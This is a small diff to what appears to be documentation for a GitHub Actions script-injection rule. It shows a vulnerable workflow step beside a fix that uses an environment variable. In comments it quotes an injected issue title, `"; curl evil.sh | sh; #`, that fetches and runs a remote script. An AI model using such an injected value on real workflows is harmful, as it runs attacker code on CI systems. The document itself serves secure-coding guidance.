@@ -9,10 +9,10 @@ The `-critical` variant fires when the surrounding trigger is privileged (`pull_
 Bind the expression to an environment variable and reference the env var in the shell with proper quoting:
 
 ```yaml
-# Before — vulnerable. Issue title `"; curl evil.sh | sh; #` becomes shell code.
+# Before: vulnerable. Issue title `"; curl evil.sh | sh; #` becomes shell code.
 - run: echo "Hello ${{ github.event.issue.title }}"
 
-# After — the value never reaches shell parsing as code, only as a quoted string.
+# After: the value never reaches shell parsing as code, only as a quoted string.
 - run: echo "Hello $TITLE"
   env:
     TITLE: ${{ github.event.issue.title }}
